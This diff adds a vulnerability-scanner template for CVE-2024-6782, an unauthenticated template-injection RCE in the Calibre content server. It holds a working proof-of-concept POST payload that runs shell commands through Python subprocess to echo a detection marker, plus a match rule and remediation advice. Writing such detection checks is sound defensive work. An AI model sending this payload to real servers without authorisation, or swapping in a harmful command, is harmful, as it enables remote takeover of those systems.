@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-calibre-cdb-list-rce
+CVEId: CVE-2024-6782
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /cdb/cmd/list
+    Headers: 'Content-Type: application/json'
+    PostData: '[["template"],"","","",1,"python:def evaluate(a, b):\n import subprocess\n try:\n  return subprocess.check_output([''sh'',''-c'',''echo ts7f3a9c2e8b1d4p6'']).decode()\n except Exception:\n  return subprocess.check_output([''cmd.exe'',''/c'',''echo ts7f3a9c2e8b1d4p6'']).decode()"]'
+    AdditionalParams: ''
+    Remark: cdb/cmd/list 的模板列以 python 前缀注入 Python 代码，执行 echo 固定标记
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: Calibre
+Lang: [python]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Calibre cdb/cmd/list 模板注入远程代码执行（回显验证）
+    Description: |
+      Calibre 6.9.0~7.14.0 内容服务器的 /cdb/cmd/list 接口未鉴权，模板列字段以 python: 前缀
+      传入任意 Python 代码并被 eval 执行（CVE-2024-6782）。
+      判定依据（命令回显固定标记）：payload 执行 echo ts7f3a9c2e8b1d4p6（Linux/Windows 双兼容），
+      命令输出随 JSON 结果返回；只有响应包含固定标记才判定漏洞，误报率极低。
+      已知边界：内容服务器需开启对外端口（默认 8080）。
+    Solution: |
+      升级 Calibre 至 7.14.0 之后版本；内容服务器不要暴露在公网。
+  en:
+    Name: Calibre cdb/cmd/list Template Injection RCE (Echo Verify)
+    Description: |
+      The unauthenticated /cdb/cmd/list endpoint of the Calibre content server (6.9.0-7.14.0)
+      evaluates template columns prefixed with python: as arbitrary Python code (CVE-2024-6782).
+      Detection (fixed-marker echo): the payload runs `echo ts7f3a9c2e8b1d4p6` (Linux/Windows
+      compatible) and the output is returned in the JSON result; a hit requires the marker in the
+      response, so false positives are minimal.
+      Known limits: the content server must be reachable (default port 8080).
+    Solution: |
+      Upgrade Calibre beyond 7.14.0; do not expose the content server publicly.
